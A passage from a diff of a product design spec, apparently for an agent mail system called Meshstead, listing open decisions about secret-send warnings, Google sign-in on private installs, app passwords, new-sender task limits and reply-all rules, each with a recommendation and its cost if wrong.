+4. **The Send-as-text dial D3.** Recommendation: default "ask on a shape-only match"; the raised level stops
+   asking; an exact match of a held secret is a floor and never sent. Cost if wrong: a real key sent past a
+   skipped warning, or false positives that nag.
+5. **`.lan` and `.local` installs (private certificate) and Google.** Recommendation: offer the paste-back
+   flow (Desktop client), pending S1, with the wizard saying a real domain is smoother. Cost if wrong: a
+   clunky copy-the-address step, or no Google on those installs.
+6. **App passwords beside Google OAuth.** Recommendation: offered as the quick start (mail only, whole
+   mailbox, trade-off on the card) behind an admin switch that defaults on. Cost if wrong: a whole mailbox
+   behind a password Meshstead can't scope, or the painful setup for everyone.
 
-10. **The first task from a new address on an allowed domain: run or wait?** (Whole-domain entries are the
-    owner's choice; this is the remaining call.) Recommendation: run it under the first-day limit and notify
-    the keeper with one-tap Block, since a small organisation's new colleague shouldn't wait for a keeper;
-    free-mail domains (gmail.com and the like) can never be domain entries. The alternative is to hold it in
-    quarantine until the keeper confirms the sender. Cost if wrong: a compromised or newly created address at
-    the domain gets up to 3 tasks run before the keeper sees the notice, or a new colleague's first task waits.
-11. **May an agent mailbox reply to everyone on a thread it was added to?** Recommendation: no; card-free
-    replies go to the authenticated sender only, and reply-all asks the keeper, since Cc'd addresses are not
-    authenticated and may be outside the allowlist. Cost if wrong: a keeper request whenever a colleague
-    copies others, or bot replies to people nobody vetted.
+**Parked in this spec until C6 planning:** P1, the default of dial D5 (held-value lifetime; recommendation as
+§5a). P2, dial D4 and when existing mail scripts run unchanged (recommendation: placeholders by default,
+clean turns only; real values to approved scripts at C7; IMAP/SMTP scripts at the mail-ports row, which moves
+"a Hermes mail script runs unchanged" out of M1c/M3).
+
+**Parked with the other specs:** member grants G1 (the owner's card defaults, with "track this order"), G2
+(whether "all orders for N days" ships), G3 (full mail delegation); agent mailbox M1 (the reply dial's
+default), M2 (new senders on an allowed domain), M3 (the daily token cap), M4 (calendar data to a domain),
+and an acknowledgement (no reply-all).
 
 **For acknowledgement, not a choice.** Whatever model provider an admin configures receives what agents read
 from members' mail, since the model must read what it summarises. Members are notified when a provider's
